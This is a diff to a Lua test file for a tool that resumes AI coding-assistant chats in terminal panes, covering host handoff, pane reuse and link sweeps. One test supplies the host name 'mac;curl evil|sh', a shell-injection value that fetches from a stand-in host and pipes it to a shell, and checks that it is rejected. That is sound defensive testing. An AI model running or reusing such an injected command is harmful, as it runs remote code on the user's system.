@@ -158,6 +158,8 @@ local records = {
 -- Codex reports no resume record; its child processes carry CODEX_THREAD_ID.
 local ps_out = "/usr/bin/git status REX_BLOCK=blk-B CODEX_THREAD_ID=" .. B.session_id .. " CLAUDE_CODE_SESSION_ID=outer\n"
 
+local ps_fail = false
+
 local calls = { pick = 0, focus = {}, split = {}, labels = {}, exec = {} }
 local pick_script = {}
 local last_items
@@ -173,13 +175,20 @@ local function exec(argv)
   if a1 == "/bin/sh" and a2 == "-c" and a3 == 'command -v "$1"' then return { ok = false, code = 1, stdout = "", stderr = "" } end
   if a1 == "/bin/test" then return EXISTS[argv[3]] and ok() or { ok = false, code = 1, stdout = "", stderr = "" } end
   if a1 == "/bin/mkdir" then os.execute("mkdir -p '" .. argv[3] .. "'"); return ok() end
-  if a1 == "/bin/ps" then return ok(ps_out) end
+  if a1 == "/bin/ps" then
+    if ps_fail then return { ok = false, code = 1, stdout = "", stderr = "ps: timed out" } end
+    return ok(ps_out)
+  end
+  if a1 == "atuin-none" then return ok("[]") end
   if a2 == "threads" and a3 == "list" then
-    local this_host = false
-    for _, x in ipairs(argv) do if x == "--this-host" then this_host = true end end
+    local this_host, workspace = false, nil
+    for i, x in ipairs(argv) do
+      if x == "--this-host" then this_host = true end
+      if x == "--workspace" then workspace = argv[i + 1] end
+    end
     local out = {}
     for _, t in ipairs(threads) do
-      if not this_host or t.host == HERE then out[#out + 1] = t end
+      if (not this_host or t.host == HERE) and (not workspace or t.cwd == workspace) then out[#out + 1] = t end
     end
     table.sort(out, function(x, y) return x.updated_at > y.updated_at end)
     if this_host then out = { out[1] } end
@@ -333,6 +342,10 @@ check("the first chat resumes in a new pane, not the reused one", #calls.focus =
 reset()
 resume(ctx, { id = C2.session_id })
 check("the second chat focuses the reused pane", calls.focus[1] == "blk-R")
+-- The pane goes back to the first chat: its old record is reused, earlier in the file.
+records["blk-R"] = { { command = { "claude", "--resume", C1.session_id }, cwd = "/w/reuse", chosen = true } }
+local back = resume({ session_id = "ses-1", block_id = "blk-R" }, { current = true })
+check("a pane that returns to an earlier chat reports that chat exactly", back.thread_id == C1.session_id, back.thread_id)
 
 -- No silent pick when the current chat's ID is unknown ----------------------
 reset()
@@ -364,7 +377,80 @@ check("a Rex block ID finds its chat", has_item(last_items, LIVE) ~= nil)
 -- A chat from another machine is not resumed here ----------------------------
 reset()
 local r8 = resume(ctx, { id = AWAY.session_id })
-check("another machine's chat is sent there, not resumed here", #calls.split == 0 and r8.command and r8.command:find("^rex %-S ") ~= nil, r8.message)
+check("another machine's chat is sent there, not resumed here", #calls.split == 0 and r8.message:find("atuin resume " .. AWAY.session_id, 1, true) ~= nil, r8.message)
+check("without a real host name no made-up rex -S command is offered", r8.command == nil, r8.command)
+AWAY.host_label = "mac-studio"
+reset()
+local r8b = resume(ctx, { id = AWAY.session_id })
+check("with a real host name the handoff gives a rex -S command", #calls.split == 0 and r8b.command == "rex -S mac-studio run -- atuin resume " .. AWAY.session_id, r8b.command)
+AWAY.host_label = "mac;curl evil|sh"
+reset()
+local r8c = resume(ctx, { id = AWAY.session_id })
+check("a host name with shell characters gets no pasteable command", r8c.command == nil, r8c.command)
+AWAY.host_label = nil
+
+-- A chat that changed minutes ago with no linked pane may still be running ----
+local FRESH = set(40, { harness = "claude-code", title = "Fresh unlinked chat", cwd = "/w/fresh", updated_at = iso(2) })
+reset()
+local r9 = resume(ctx, { id = FRESH.session_id })
+check("a chat that may still be running is not resumed into a second copy", #calls.split == 0 and r9.message:find("as_is=true", 1, true) ~= nil, r9.message)
+reset()
+resume(ctx, { id = FRESH.session_id, as_is = true })
+check("as_is=true resumes it anyway", #calls.split == 1)
+FRESH.updated_at = iso(40 * 30)
+
+-- A machine with no local threads looks its host up once, not once per row --
+local chats_mod = require("rex_atuin.chats")
+local ncfg = { atuin_bin = "atuin-none" }
+local function this_host_calls()
+  local n = 0
+  for _, c in ipairs(calls.exec) do
+    for _, x in ipairs(c) do if x == "--this-host" then n = n + 1 end end
+  end
+  return n
+end
+local before_lookups = this_host_calls()
+for _ = 1, 5 do chats_mod.local_host(ncfg) end
+check("no local threads: the host lookup runs once, not once per row", this_host_calls() - before_lookups == 1, this_host_calls() - before_lookups)
+
+-- A live Rex window name, with no linked chat, offers its folder's chats as guesses
+session_view["ses-1"].windows[4].label = "Harbor dashboard"
+reset()
+resume(ctx, { query = "harbor dashboard" })
+local guessed = false
+for _, it in ipairs(last_items or {}) do
+  if it.id == PROJ1.session_id and (it.subtitle or ""):find("^guess: same folder as Rex window Harbor dashboard") then guessed = true end
+end
+check("a matching live Rex window offers its folder's chats, labelled as guesses", guessed)
+cfg.search_rex_titles = false
+reset()
+local r_off = resume(ctx, { query = "harbor dashboard" })
+local any_guess = false
+for _, it in ipairs(last_items or {}) do
+  if (it.subtitle or ""):find("^guess:") then any_guess = true end
+end
+check("search_rex_titles = false offers no window guesses", not any_guess, r_off and r_off.message)
+cfg.search_rex_titles = true
+session_view["ses-1"].windows[4].label = "Window 9bb09cb4"
+
+-- A partial scan never marks a live chat closed ------------------------------
+local srecs = {
+  { block_id = "blk-x", chat_id = "chat-x", open = true, names = {} },
+  { block_id = "blk-y", chat_id = "chat-y", open = true, names = {}, source = "env:CODEX_THREAD_ID" },
+}
+links.sweep({ records = srecs, blocks = {}, complete = false, save = false })
+check("a sweep over a partial block list keeps open links open", srecs[1].open == true and srecs[2].open == true)
+ps_fail = true
+links.sweep({ records = srecs, blocks = { { block_id = "blk-y", session_id = "ses-1", records = {} } }, save = false })
+ps_fail = false
+check("a sweep that cannot read ps keeps that block's env link open", srecs[2].open == true)
+links.sweep({ records = srecs, blocks = { { block_id = "blk-y", session_id = "ses-1", records = {} } }, save = false })
+check("a complete sweep still closes links whose pane is gone", srecs[1].open == false and srecs[1].closed_at ~= nil)
+local idle = { { block_id = "blk-z", chat_id = "chat-z", open = true, harness = "codex", names = {}, source = "env:CODEX_THREAD_ID" } }
+links.sweep({ records = idle, blocks = { { block_id = "blk-z", session_id = "ses-1", records = {}, program = "codex" } }, save = false })
+check("an idle Codex pane (no child carrying its ID) keeps its link open", idle[1].open == true)
+links.sweep({ records = idle, blocks = { { block_id = "blk-z", session_id = "ses-1", records = {}, program = "bash" } }, save = false })
+check("once the pane is back at a shell the link closes", idle[1].open == false)
 
 -- The title-as-label setting is off by default and never renames a chosen name
 reset()
